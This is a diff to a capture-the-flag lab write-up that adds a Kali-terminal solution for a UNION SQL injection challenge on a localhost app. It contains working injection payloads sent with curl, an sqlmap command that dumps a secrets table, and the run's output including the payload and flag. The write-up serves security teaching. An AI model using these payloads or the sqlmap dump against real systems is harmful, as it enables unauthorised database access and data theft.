@@ -163,6 +163,43 @@ $ python3 solves/s08_sqli.py
 
 **Why it works:** The query is built with an f-string. The `'` closes the LIKE string, `UNION SELECT` appends attacker-chosen rows, and `-- -` comments out the trailing `%'`. A parameterised query (`... LIKE ?`, with `f"%{q}%"` as a bound value) would make the input pure data.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s08 -->
+_File: `challenges/web/scripts/lab/solves/s08_sqli.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 08 UNION SQL injection from a Kali terminal: confirm by hand with curl, then let sqlmap dump the table.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/sqli/products
+curl -s -G $U --data-urlencode "q='" | head -c 200; echo
+curl -s -G $U --data-urlencode "q=zzz' UNION SELECT 1,name,sql FROM sqlite_master WHERE type='table'-- -" | jq -c '.results[]' | head -3
+sqlmap -u "$U?q=x" -p q --batch --dbms=sqlite --dump -T secrets --flush-session --output-dir /tmp/wk/sqlmap --disable-coloring 2>&1 \
+  | grep -E 'Type:|Payload:|FLAG' | tee /tmp/wk/w08
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w08 | head -1)"
+```
+<!-- END demo-kali s08 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s08 -->
+```text
+$ bash solves/s08_sqli.sh
+{"error":"unrecognized token: \"'\"","query":"SELECT id, name, price FROM products WHERE name LIKE '%'%'"}
+
+[1,"products","CREATE TABLE products(id INTEGER, name TEXT, price REAL)"]
+[1,"secrets","CREATE TABLE secrets(id INTEGER, flag TEXT)"]
+[1,"users","CREATE TABLE users(id INTEGER, username TEXT, password TEXT)"]
+    Type: UNION query
+    Payload: q=x' UNION ALL SELECT NULL,CHAR(113,122,122,118,113)||CHAR(109,76,82,72,98,69,83,69,107,75,107,117,113,116,90,88,106,65,74,68,98,68,115,100,65,83,80,118,121,67,120,100,73,98,89,106,119,65,97,106)||CHAR(113,98,118,106,113),NULL-- weTD
+| 1  | FLAG{union_select_all_the_things} |
+[+] FLAG: FLAG{union_select_all_the_things}
+```
+<!-- END demo-kali-output s08 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
